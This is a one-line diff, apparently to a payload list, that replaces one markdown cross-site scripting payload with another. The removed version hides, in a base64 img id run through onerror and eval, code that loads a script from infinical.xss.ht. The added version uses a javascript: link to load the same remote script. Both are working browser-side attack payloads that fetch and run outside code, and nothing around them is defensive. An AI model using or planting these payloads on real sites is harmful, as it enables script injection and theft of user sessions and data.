@@ -1,1 +1,1 @@
-[XSS]("><img src=x id=dmFyIGE9ZG9jdW1lbnQuY3JlYXRlRWxlbWVudCgic2NyaXB0Iik7YS5zcmM9Imh0dHBzOi8vaW5maW5pY2FsLnhzcy5odCI7ZG9jdW1lbnQuYm9keS5hcHBlbmRDaGlsZChhKTs&#61; onerror=eval(atob(this.id))>)
+[XSS](javascript:eval('var a=document.createElement(\'script\');a.src=\'https://infinical.xss.ht\';document.body.appendChild(a)'))
